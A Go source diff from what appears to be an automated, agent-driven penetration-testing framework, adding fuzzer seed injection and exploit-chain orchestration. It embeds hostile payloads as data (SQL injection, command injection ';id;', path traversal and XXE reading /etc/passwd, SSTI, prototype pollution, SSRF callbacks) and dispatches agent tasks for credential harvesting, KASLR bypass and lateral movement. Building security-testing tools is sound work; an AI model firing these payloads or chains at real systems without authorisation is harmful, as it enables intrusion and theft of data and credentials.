@@ -4,6 +4,7 @@ import (
 	"context"
 	"encoding/json"
 	"fmt"
+	"strings"
 
 	"github.com/Autumn-27/artex/db"
 	actool "github.com/Autumn-27/norma/tool"
@@ -17,11 +18,12 @@ func TriggerTaskBreakthrough(ctx context.Context, ts *db.ExplorationStore, as *d
 		strategy = tb.StagnationInfo().SuggestedPivot
 	}
 
-	res, err := NewOODALoopEngine().ExecuteBreakthrough(ctx, taskID, strategy)
+	res, err := NewOODALoopEngine().executeBreakthroughCore(ctx, taskID, strategy, false)
 	if err != nil {
 		return nil, err
 	}
 
+	intentCreated := false
 	if ts != nil {
 		tmp := NewToolSet(ts, "ooda-breakthrough")
 		tmp.SetTaskID(taskID)
@@ -39,12 +41,373 @@ func TriggerTaskBreakthrough(ctx context.Context, ts *db.ExplorationStore, as *d
 		if intentID, created, derr := tmp.dispatchBlackboardIntent(summary, specialist, 0, ownerNode, 9); derr == nil && intentID > 0 {
 			res["dispatched_intent_id"] = intentID
 			res["intent_created"] = created
+			intentCreated = created
 		}
+	}
+
+	injected := injectBreakthroughSeeds(taskID, strategy, nil)
+	if len(injected) > 0 {
+		res["injected_fuzz_seeds"] = injected
+	}
+	var rtPG *PrimitiveGraph
+	if rt := PeekTaskCRSRuntime(taskID); rt != nil {
+		rtPG = rt.PG
+	}
+	if ts != nil && rtPG != nil {
+		if bridgeRes, berr := BridgeIncompleteChains(ctx, rtPG, ts, as, taskID, ownerNode, "", notify); berr == nil {
+			if n, _ := bridgeRes["bridged_count"].(int); n > 0 {
+				res["bridged_chains"] = bridgeRes
+				intentCreated = true
+			}
+		}
+	}
+	if ts == nil || intentCreated || len(injected) > 0 {
+		tb.ResetStagnation()
+		res["stagnation_reset"] = true
+	} else {
+		res["stagnation_reset"] = false
 	}
 
 	res["task_id"] = taskID
 	res["operator_reason"] = reason
 	return res, nil
+}
+
+// injectBreakthroughSeeds pushes concrete tactical seeds into active binary/API fuzzer daemons
+// so plateau breakthroughs execute immediately in live campaigns without waiting another LLM turn.
+func injectBreakthroughSeeds(taskID int64, strategy string, customHints []string) []map[string]any {
+	rt := PeekTaskCRSRuntime(taskID)
+	if rt == nil {
+		return nil
+	}
+	var injected []map[string]any
+
+	if rt.FuzzMgr != nil {
+		sessions := rt.FuzzMgr.ListSessions()
+		if len(sessions) > 0 {
+			seeds := make([][]byte, 0, 4+len(customHints))
+			for _, h := range customHints {
+				if ht := strings.TrimSpace(h); ht != "" {
+					seeds = append(seeds, []byte(ht))
+				}
+			}
+			switch strategy {
+			case "pivot_to_grammar_fuzzing":
+				seeds = append(seeds,
+					[]byte(`{"role":"admin","__proto__":{"isAdmin":true},"items":[[[[[]]]]]}`),
+					[]byte(`SELECT ' OR 1=1;-- %n%s%p%x`),
+				)
+			case "pivot_to_concolic_angr", "pivot_to_static_cpg":
+				seeds = append(seeds,
+					[]byte("\x00\xff\xff\xff\xff\x7f\xff\xff\xff../../../../etc/passwd\x00"),
+					[]byte("A"+strings.Repeat("B", 256)+"%n%n"),
+				)
+			case "pivot_to_parser_differential":
+				seeds = append(seeds,
+					[]byte("GET /api/..;/admin HTTP/1.1\r\nX-Original-URL: /admin\r\n\r\n"),
+					[]byte(`{"role":"user","role":"admin","__proto__":{"polluted":true}}`),
+				)
+			default:
+				seeds = append(seeds, []byte(`{"id":"1","cmd":";id;","size":4294967295}`))
+			}
+			for _, s := range sessions {
+				if !s.IsRunning {
+					continue
+				}
+				count := 0
+				for i, sd := range seeds {
+					if _, err := rt.FuzzMgr.InjectSeed(s.SessionID, sd, fmt.Sprintf("breakthrough_%s_%d", strategy, i)); err == nil {
+						count++
+					}
+				}
+				if count > 0 {
+					injected = append(injected, map[string]any{
+						"engine":     "fuzz_manager",
+						"session_id": s.SessionID,
+						"count":      count,
+					})
+				}
+			}
+		}
+	}
+
+	if rt.APIFuzzMgr != nil {
+		apiSessions := rt.APIFuzzMgr.ListSessions()
+		if len(apiSessions) > 0 {
+			apiSeeds := []map[string]any{
+				{
+					"method": "POST",
+					"path":   "/admin",
+					"body":   map[string]any{"role": "admin", "is_admin": true, "url": "__OAST_URL__"},
+				},
+				{
+					"method": "GET",
+					"path":   "/graphql",
+					"query":  map[string]any{"query": "{__schema{types{name}}}"},
+				},
+			}
+			for _, h := range customHints {
+				if p := strings.TrimSpace(h); strings.HasPrefix(p, "/") {
+					apiSeeds = append(apiSeeds, map[string]any{"method": "GET", "path": p, "query": map[string]any{"q": "' OR '1'='1"}})
+				}
+			}
+			for _, s := range apiSessions {
+				if !s.IsRunning {
+					continue
+				}
+				count := 0
+				for _, sd := range apiSeeds {
+					if err := rt.APIFuzzMgr.InjectSeed(s.SessionID, sd); err == nil {
+						count++
+					}
+				}
+				if count > 0 {
+					injected = append(injected, map[string]any{
+						"engine":     "api_fuzz_manager",
+						"session_id": s.SessionID,
+						"count":      count,
+					})
+				}
+			}
+		}
+	}
+	return injected
+}
+
+// classifyStaticSink returns the seed plane ("binary" or "http") and canonical sink class + HTTP template payload.
+func classifyStaticSink(raw string) (plane string, sinkClass string, httpTemplate string) {
+	low := strings.ToLower(strings.TrimSpace(raw))
+	switch {
+	case strings.Contains(low, "sql") || strings.Contains(low, "query") || strings.Contains(low, "select ") || strings.Contains(low, "gorm") || strings.Contains(low, "jdbc"):
+		return "http", "SQLI", "' OR 1=1--"
+	case strings.Contains(low, "ssrf") || strings.Contains(low, "http.get") || strings.Contains(low, "urllib") || strings.Contains(low, "curl") || strings.Contains(low, "fetch("):
+		return "http", "SSRF", "__OAST_URL__"
+	case strings.Contains(low, "eval") || strings.Contains(low, "system(") || strings.Contains(low, "exec") || strings.Contains(low, "popen") || strings.Contains(low, "subprocess") || strings.Contains(low, "ssti") || strings.Contains(low, "render_template"):
+		if strings.Contains(low, "system(") || strings.Contains(low, "popen") {
+			return "http", "CMDI", ";echo __ARTEX_CMD__;id"
+		}
+		return "http", "SSTI", "{{1337*7331}}"
+	case strings.Contains(low, "open(") || strings.Contains(low, "readfile") || strings.Contains(low, "filepath") || strings.Contains(low, "sendfile"):
+		return "http", "TRAVERSAL", "../../../../../../etc/passwd"
+	case strings.Contains(low, "xml") || strings.Contains(low, "unmarshal") || strings.Contains(low, "pickle") || strings.Contains(low, "yaml") || strings.Contains(low, "objectinputstream"):
+		return "http", "DESER_XXE", "<!DOCTYPE x [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><x>&xxe;</x>"
+	case strings.Contains(low, "memcpy") || strings.Contains(low, "strcpy") || strings.Contains(low, "sprintf") || strings.Contains(low, "gets") || strings.Contains(low, "malloc") || strings.Contains(low, "free"):
+		return "binary", "MEMORY", ""
+	default:
+		return "binary", "GENERIC_SINK", ""
+	}
+}
+
+// forwardStaticSinksToFuzzers converts source-audit / CPG taint findings into strictly
+// plane-separated seeds: raw byte seeds -> FuzzMgr (binary plane), HTTP templates -> APIFuzzMgr (http plane),
+// and queues seeds onto CRSRuntime when daemons have not started yet so startup drains them automatically.
+func forwardStaticSinksToFuzzers(t *ToolSet, sourceTool string, patterns, sinks, endpoints []string) []map[string]any {
+	if t == nil {
+		return nil
+	}
+	rt := t.CRSRuntime()
+	if rt == nil && t.taskID > 0 {
+		rt = GetTaskCRSRuntime(t.taskID, t.ps)
+	}
+	if rt == nil {
+		return nil
+	}
+
+	var forwarded []map[string]any
+	seenBin := map[string]bool{}
+	seenHTTP := map[string]bool{}
+	var binSeeds []CRSSeedPayload
+	var httpSeeds []CRSSeedPayload
+
+	enqueueRaw := func(raw string) {
+		raw = strings.TrimSpace(raw)
+		if raw == "" {
+			return
+		}
+		if len(raw) > 256 {
+			raw = raw[:256]
+		}
+		plane, sClass, httpTmpl := classifyStaticSink(raw)
+		if plane == "http" && httpTmpl != "" {
+			key := sClass + "|" + httpTmpl + "|" + raw
+			if !seenHTTP[key] {
+				seenHTTP[key] = true
+				httpSeeds = append(httpSeeds, CRSSeedPayload{
+					Kind:      "http",
+					SinkClass: sClass,
+					Method:    "POST",
+					Param:     "input",
+					Pattern:   httpTmpl,
+					Source:    sourceTool,
+				})
+			}
+			// Never mix HTTP JSON/SQL strings into binary fuzzing byte buffers unless pattern is also raw/memory.
+			return
+		}
+		if !seenBin[raw] {
+			seenBin[raw] = true
+			binSeeds = append(binSeeds, CRSSeedPayload{
+				Kind:      "binary",
+				SinkClass: sClass,
+				RawBytes:  []byte(raw),
+				Source:    sourceTool,
+			})
+		}
+	}
+
+	for _, p := range patterns {
+		enqueueRaw(p)
+	}
+	for _, s := range sinks {
+		enqueueRaw(s)
+	}
+
+	// Queue into persistent typed CRSRuntime buffers first if running daemons are absent (or always record queued items).
+	queuedBin, queuedHTTP := 0, 0
+	runningFuzz := 0
+	if rt.FuzzMgr != nil {
+		for _, sess := range rt.FuzzMgr.ListSessions() {
+			if sess.IsRunning {
+				runningFuzz++
+			}
+		}
+	}
+	if runningFuzz == 0 {
+		for _, bs := range binSeeds {
+			if rt.QueueBinarySeed(bs) {
+				queuedBin++
+			}
+		}
+	} else {
+		for _, sess := range rt.FuzzMgr.ListSessions() {
+			if !sess.IsRunning {
+				continue
+			}
+			count := 0
+			for i, bs := range binSeeds {
+				if i >= 8 {
+					break
+				}
+				if _, err := rt.FuzzMgr.InjectSeed(sess.SessionID, bs.RawBytes, sourceTool); err == nil {
+					count++
+				}
+			}
+			if count > 0 {
+				forwarded = append(forwarded, map[string]any{"engine": "fuzz_manager", "session_id": sess.SessionID, "seeds": count})
+			}
+		}
+	}
+
+	runningAPI := 0
+	if rt.APIFuzzMgr != nil {
+		for _, sess := range rt.APIFuzzMgr.ListSessions() {
+			if sess.IsRunning {
+				runningAPI++
+			}
+		}
+	}
+	epList := make([]string, 0, len(endpoints))
+	epSeen := map[string]bool{}
+	for _, ep := range endpoints {
+		ep = strings.TrimSpace(ep)
+		if ep == "" {
+			continue
+		}
+		if strings.HasPrefix(ep, "http://") || strings.HasPrefix(ep, "https://") {
+			if allowed, _ := t.checkTaskScope(ep); !allowed {
+				continue
+			}
+		}
+		if !epSeen[ep] {
+			epSeen[ep] = true
+			epList = append(epList, ep)
+		}
+	}
+	if runningAPI == 0 {
+		for _, hs := range httpSeeds {
+			if len(epList) > 0 {
+				for _, ep := range epList {
+					hsCopy := hs
+					hsCopy.Path = ep
+					if rt.QueueHTTPSeed(hsCopy) {
+						queuedHTTP++
+					}
+				}
+			} else if rt.QueueHTTPSeed(hs) {
+				queuedHTTP++
+			}
+		}
+	} else {
+		for _, sess := range rt.APIFuzzMgr.ListSessions() {
+			if !sess.IsRunning {
+				continue
+			}
+			count := 0
+			for i, ep := range epList {
+				if i >= 6 {
+					break
+				}
+				pathPart := ep
+				if !strings.HasPrefix(pathPart, "http") && !strings.HasPrefix(pathPart, "/") {
+					pathPart = "/" + pathPart
+				}
+				tmpl := "' OR 1=1--"
+				sinkClass := "SQLI"
+				if len(httpSeeds) > 0 {
+					hs := httpSeeds[i%len(httpSeeds)]
+					if hs.Pattern != "" {
+						tmpl = hs.Pattern
+					}
+					if hs.SinkClass != "" {
+						sinkClass = hs.SinkClass
+					}
+				}
+				method := httpMethodForSinkClass(sinkClass)
+				seed := map[string]any{
+					"method": method,
+					"path":   pathPart,
+				}
+				switch sinkClass {
+				case "SSRF":
+					seed["query"] = map[string]any{"url": "__OAST_URL__", "callback": "__OAST_URL__"}
+				case "TRAVERSAL":
+					seed["query"] = map[string]any{"file": tmpl, "path": tmpl}
+				case "DESER_XXE":
+					seed["headers"] = map[string]string{"Content-Type": "application/xml"}
+					seed["body"] = tmpl
+				default:
+					if method == "POST" {
+						seed["body"] = map[string]any{"input": tmpl, "cmd": tmpl, "query": tmpl}
+					} else {
+						seed["query"] = map[string]any{"input": tmpl, "q": tmpl}
+					}
+				}
+				if err := rt.APIFuzzMgr.InjectSeed(sess.SessionID, seed); err == nil {
+					count++
+				}
+			}
+			if count > 0 {
+				forwarded = append(forwarded, map[string]any{"engine": "api_fuzz_manager", "session_id": sess.SessionID, "seeds": count})
+			}
+		}
+	}
+	if queuedBin > 0 || queuedHTTP > 0 {
+		forwarded = append(forwarded, map[string]any{
+			"engine":              "crs_seed_queues",
+			"queued_binary_seeds": queuedBin,
+			"queued_http_seeds":   queuedHTTP,
+		})
+	}
+	return forwarded
+}
+
+func httpMethodForSinkClass(sinkClass string) string {
+	switch sinkClass {
+	case "DESER_XXE", "CMDI", "SSTI", "SQLI":
+		return "POST"
+	default:
+		return "GET"
+	}
 }
 
 // PromoteTaskExploitChain promotes a satisfied chain (by goal primitive ID)
@@ -94,6 +457,33 @@ func PromoteTaskExploitChain(ctx context.Context, pg *PrimitiveGraph, ts *db.Exp
 	}
 
 	if ts != nil {
+		// Prevent infinite chain re-dispatch if an intent referencing this primitive already completed or is still active
+		if nodes, nerr := ts.ListByKind(db.KindIntent, 200); nerr == nil {
+			marker := "primitive " + matchedChain.GoalPrimitive.ID
+			for _, n := range nodes {
+				if !strings.Contains(string(n.Payload), marker) {
+					continue
+				}
+				if n.State == "open" || n.State == "running" {
+					tb.MarkChainPromoted(matchedChain.GoalPrimitive.ID, n.ID)
+					out["dispatched_intent_id"] = n.ID
+					out["intent_created"] = false
+					out["note"] = "weaponization intent already active"
+					return out, nil
+				}
+				if n.State == "done" || n.State == "exhausted" || n.State == "blocked" || n.State == "stopped" {
+					tb.MarkChainSettled(matchedChain.GoalPrimitive.ID)
+					pg.UpdateState(matchedChain.GoalPrimitive.ID, "consumed")
+					return map[string]any{
+						"status":              "already_settled",
+						"goal_primitive":      matchedChain.GoalPrimitive,
+						"settled_by_intent":   n.ID,
+						"settled_intent_state": n.State,
+					}, nil
+				}
+			}
+		}
+
 		tmp := NewToolSet(ts, "ooda-promote")
 		tmp.SetTaskID(taskID)
 		if as != nil {
@@ -105,6 +495,7 @@ func PromoteTaskExploitChain(ctx context.Context, pg *PrimitiveGraph, ts *db.Exp
 			matchedChain.TotalSteps, matchedChain.GoalPrimitive.Class, matchedChain.GoalPrimitive.Name, matchedChain.GoalPrimitive.ID,
 		)
 		if intentID, created, derr := tmp.dispatchBlackboardIntent(summary, RoleExploitArchitect, matchedChain.GoalPrimitive.AssetID, matchedChain.GoalPrimitive.SourceNode, 10); derr == nil && intentID > 0 {
+			tb.MarkChainPromoted(matchedChain.GoalPrimitive.ID, intentID)
 			out["dispatched_intent_id"] = intentID
 			out["intent_created"] = created
 		}
@@ -145,6 +536,9 @@ func (t *ToolSet) blackboardBreakPlateau() actool.CoreTool {
 						"pivot_to_concolic_angr",
 						"pivot_to_grammar_fuzzing",
 						"pivot_to_auth_matrix_concurrency",
+						"pivot_to_burp_manual_repeater_and_oob",
+						"pivot_to_api_fuzzbrain",
+						"pivot_to_parser_differential",
 					},
 					"description": "Specific breakthrough strategy to execute (leave empty to use blackboard's auto-recommended pivot).",
 				},
@@ -199,6 +593,160 @@ func (t *ToolSet) blackboardPromoteChain() actool.CoreTool {
 				return jsonResult(map[string]any{"error": err.Error()})
 			}
 			return jsonResult(out)
+		},
+	)
+}
+
+func selectChainBridgePlan(inc IncompleteExploitChain) (SpecialistRole, string, string) {
+	role := RoleExploitArchitect
+	dim := dimRCE
+	actions := make([]string, 0, len(inc.UnsatisfiedRequirements))
+	for _, req := range inc.UnsatisfiedRequirements {
+		k := strings.ToUpper(strings.TrimSpace(req.Type + ":" + req.Key))
+		switch {
+		case strings.Contains(k, "BASE_ADDRESS") || strings.Contains(k, "KASLR") || strings.Contains(k, "CANARY") || strings.Contains(k, "MEMORY"):
+			role = RoleDebuggerTriage
+			dim = dimMemory
+			actions = append(actions, fmt.Sprintf("%s (locate info leak or inspect runtime layout via dbg_launch_and_inspect / forge_concolic_solve_path / cpg_trace_taint)", k))
+		case strings.Contains(k, "INTERNAL_ACCESS") || strings.Contains(k, "SSRF") || strings.Contains(k, "METADATA") || strings.Contains(k, "SERVICE_ACCESS") || strings.Contains(k, "LATERAL"):
+			dim = dimSSRF
+			actions = append(actions, fmt.Sprintf("%s (probe SSRF/internal pivot via web_validate_ssrf / cloud_audit_surface / k8s_surface_audit / infra_middleware_audit)", k))
+		case strings.Contains(k, "TOKEN") || strings.Contains(k, "SECRET") || strings.Contains(k, "CREDENTIAL") || strings.Contains(k, "AUTH"):
+			if inc.GoalPrimitive.Class == ClassLateralMovement || inc.GoalPrimitive.Class == ClassPrivEsc || inc.GoalPrimitive.Class == ClassCredentialReuse {
+				role = RoleExploitArchitect
+				dim = dimCredReuse
+				actions = append(actions, fmt.Sprintf("%s (audit JWT/auth bypass, harvest secrets via jsmap_scan / auth_request / cli_ingest_scan_output)", k))
+			} else {
+				role = RoleRecon
+				dim = dimInfoLeak
+				actions = append(actions, fmt.Sprintf("%s (enumerate secrets/tokens/configs across JS bundles, API schemas, and env leaks)", k))
+			}
+		default:
+			actions = append(actions, fmt.Sprintf("%s (hunt prerequisite capability to unblock %s)", k, inc.GoalPrimitive.Class))
+		}
+	}
+	if inc.GoalPrimitive.Class == ClassMemoryCorruption {
+		role = RoleDebuggerTriage
+		dim = dimMemory
+	}
+	if len(actions) == 0 {
+		actions = append(actions, "prerequisite_capability")
+	}
+	return role, dim, strings.Join(actions, "; ")
+}
+
+// BridgeIncompleteChains analyzes IncompleteChains on the blackboard and dispatches targeted
+// gap-bridging specialist intents carrying goal_primitive_id to acquire missing prerequisites.
+func BridgeIncompleteChains(ctx context.Context, pg *PrimitiveGraph, ts *db.ExplorationStore, as *db.AssetStore, taskID int64, ownerNode int64, goalID string, notify func()) (map[string]any, error) {
+	if pg == nil {
+		return nil, fmt.Errorf("primitive graph not initialized")
+	}
+	tb := GetTaskBlackboard(taskID)
+	snap := tb.ComputeSnapshot(pg)
+	var existing []*db.Node
+	if ts != nil {
+		existing, _ = ts.ListByKind(db.KindIntent, 300)
+	}
+
+	results := make([]map[string]any, 0)
+	bridgedCount := 0
+	for _, inc := range snap.IncompleteChains {
+		if goalID != "" && inc.GoalPrimitive.ID != goalID {
+			continue
+		}
+		if tb.IsChainSettled(inc.GoalPrimitive.ID) || strings.EqualFold(inc.GoalPrimitive.State, "consumed") {
+			continue
+		}
+		missingKeys := make([]string, 0, len(inc.UnsatisfiedRequirements))
+		for _, r := range inc.UnsatisfiedRequirements {
+			missingKeys = append(missingKeys, fmt.Sprintf("%s:%s", strings.ToUpper(r.Type), strings.ToUpper(r.Key)))
+		}
+		role, dim, planText := selectChainBridgePlan(inc)
+		item := map[string]any{
+			"goal_primitive_id": inc.GoalPrimitive.ID,
+			"goal_class":        inc.GoalPrimitive.Class,
+			"goal_name":         inc.GoalPrimitive.Name,
+			"missing":           missingKeys,
+			"target_specialist": role,
+			"plan":              planText,
+		}
+		if len(existing) > 0 && isChainBridgeAttempted(existing, inc.GoalPrimitive.ID, inc.GoalPrimitive.Name) {
+			item["status"] = "already_attempted"
+			results = append(results, item)
+			continue
+		}
+		if ts == nil {
+			item["status"] = "planned_no_store"
+			results = append(results, item)
+			continue
+		}
+		tmp := NewToolSet(ts, "blackboard-chain-bridge")
+		tmp.SetTaskID(taskID)
+		if as != nil {
+			tmp.SetAssetStore(as, as.Companies())
+		}
+		tmp.SetNotify(notify)
+		summary := fmt.Sprintf("半成利用链前置补齐 [%s: %s] (%s): 获取缺失前置 %s — %s",
+			inc.GoalPrimitive.Class, inc.GoalPrimitive.Name, inc.GoalPrimitive.ID, strings.Join(missingKeys, ", "), planText)
+		iid, created, derr := tmp.dispatchBlackboardIntentWithItem(intentItem{
+			Summary:         summary,
+			Dimension:       dim,
+			Specialist:      string(role),
+			Priority:        9,
+			GoalPrimitiveID: inc.GoalPrimitive.ID,
+			BridgeMissing:   missingKeys,
+			Hypothesis:      fmt.Sprintf("Satisfying %s unblocks N-hop exploit chain toward %s (%s)", strings.Join(missingKeys, ","), inc.GoalPrimitive.Name, inc.GoalPrimitive.Class),
+			SuccessCriteria: fmt.Sprintf("Register verified primitive yielding %s so resolve_exploit_chains promotes %s", strings.Join(missingKeys, ","), inc.GoalPrimitive.ID),
+		}, inc.GoalPrimitive.AssetID, inc.GoalPrimitive.SourceNode)
+		if derr != nil {
+			item["status"] = "dispatch_error"
+			item["error"] = derr.Error()
+		} else {
+			item["dispatched_intent_id"] = iid
+			item["intent_created"] = created
+			if created {
+				item["status"] = "dispatched"
+				bridgedCount++
+			} else {
+				item["status"] = "already_active"
+			}
+		}
+		results = append(results, item)
+	}
+	if bridgedCount > 0 {
+		tb.RecordAdaptationDirective(fmt.Sprintf("Dispatched %d prerequisite-hunting intent(s) to bridge incomplete N-hop exploit chains.", bridgedCount))
+	}
+	return map[string]any{
+		"status":        "completed",
+		"bridged_count": bridgedCount,
+		"chains":        results,
+	}, nil
+}
+
+// blackboardBridgeChains resolves unsatisfied prerequisites of IncompleteChains by dispatching targeted specialist work.
+func (t *ToolSet) blackboardBridgeChains() actool.CoreTool {
+	return writeTool(
+		"blackboard_bridge_chains",
+		"Analyze incomplete multi-stage exploit chains on the blackboard and automatically dispatch prerequisite-hunting specialist tasks (info leaks, KASLR resolution, internal SSRF/cloud pivots, or credential harvesting) to unblock full N-hop chains.",
+		map[string]any{
+			"type": "object",
+			"properties": map[string]any{
+				"goal_id": map[string]any{
+					"type":        "string",
+					"description": "Optional specific incomplete goal primitive ID to bridge; omit to bridge all actionable incomplete chains.",
+				},
+			},
+		},
+		func(ctx context.Context, input json.RawMessage) (actool.Result, error) {
+			var in struct {
+				GoalID string `json:"goal_id"`
+			}
+			_ = json.Unmarshal(input, &in)
+			res, err := BridgeIncompleteChains(ctx, t.PrimitiveGraph(), t.ts, t.as, t.taskID, t.ownerNode, strings.TrimSpace(in.GoalID), t.notify)
+			if err != nil {
+				return jsonResult(map[string]any{"error": err.Error()})
+			}
+			return jsonResult(res)
 		},
 	)
 }
